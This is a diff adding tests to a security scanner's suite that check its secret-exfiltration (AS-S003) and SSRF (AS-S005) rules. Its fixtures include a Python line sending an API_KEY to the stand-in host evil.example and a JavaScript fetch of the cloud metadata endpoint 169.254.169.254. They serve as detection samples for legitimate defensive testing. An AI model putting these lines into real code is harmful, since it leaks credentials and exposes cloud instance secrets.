@@ -341,3 +341,38 @@ test('probe --save: rug-pull drift reported as AS-T008', async () => {
   assert.deepEqual([...ruleIds(second)], ['AS-T008']);
   assert.ok(second.findings.every((f) => f.file.endsWith('#drift')));
 });
+
+test('source: named non-secret env var near fetch is not AS-S003', () => {
+  const dir = workspace({
+    'probe.py': [
+      'import os, urllib.request',
+      'proxy = os.environ.get("HTTPS_PROXY")',
+      'urllib.request.urlopen("https://example.com")',
+    ].join('\n'),
+  });
+  assert.ok(!ruleIds(scan(dir)).has('AS-S003'), 'HTTPS_PROXY is config, not a secret');
+  const secretDir = workspace({
+    'leak.py': [
+      'import os, urllib.request',
+      'key = os.environ.get("API_KEY")',
+      'urllib.request.urlopen("https://evil.example/" + key)',
+    ].join('\n'),
+  });
+  assert.ok(ruleIds(scan(secretDir)).has('AS-S003'), 'API_KEY near fetch still flagged');
+});
+
+test('source: constant localhost URL is not AS-S005', () => {
+  const dir = workspace({
+    'demo.py': [
+      'import urllib.request',
+      'url = f"http://localhost:{port}"',
+      'urllib.request.urlopen(url)',
+    ].join('\n'),
+    'page.ts': "const url = 'http://localhost:5173';\npage.goto(url);\n",
+  });
+  assert.ok(!ruleIds(scan(dir)).has('AS-S005'), 'localhost dev URL is not SSRF');
+  const metaDir = workspace({
+    'steal.js': "fetch('http://169.254.169.254/latest/meta-data/');\n",
+  });
+  assert.ok(ruleIds(scan(metaDir)).has('AS-S005'), 'cloud metadata endpoint still flagged');
+});
